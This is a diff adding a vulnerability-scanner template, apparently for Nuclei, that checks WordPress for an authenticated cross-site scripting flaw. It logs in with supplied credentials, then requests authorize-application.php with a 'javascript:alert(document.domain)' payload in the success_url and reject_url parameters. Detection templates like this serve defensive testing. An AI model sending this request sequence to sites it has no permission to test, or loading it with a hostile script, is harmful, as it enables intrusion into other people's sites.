@@ -1,0 +1,52 @@
+id: application-pass-xss
+info:
+  name: WordPress Core 5.6 and 6.3.1 - Cross-Site Scripting
+  severity: medium
+  tags:
+  - wpscan
+  - wp
+  - wordpress
+  - authenticated
+  - xss
+  - vuln
+requests:
+- raw:
+  - 'GET /wp-login.php HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - contains(body, "/wp-content/plugins")
+    condition: and
+- raw:
+  - 'POST /wp-login.php HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    log={{username}}&pwd={{password}}&wp-submit=Log+In&testcookie=1
+
+    '
+  - 'GET /wp-admin/authorize-application.php?success_url=javascript%3Aalert%28document.domain%29&reject_url=javascript%3Aalert%28document.domain%29
+    HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - contains(body_2, "javascript:alert(document.domain)")
+    - contains(content_type_2, "text/html")
+    - status_code_2 == 200
+    condition: and
+fingerprint:
+  technologies:
+  - wordpress
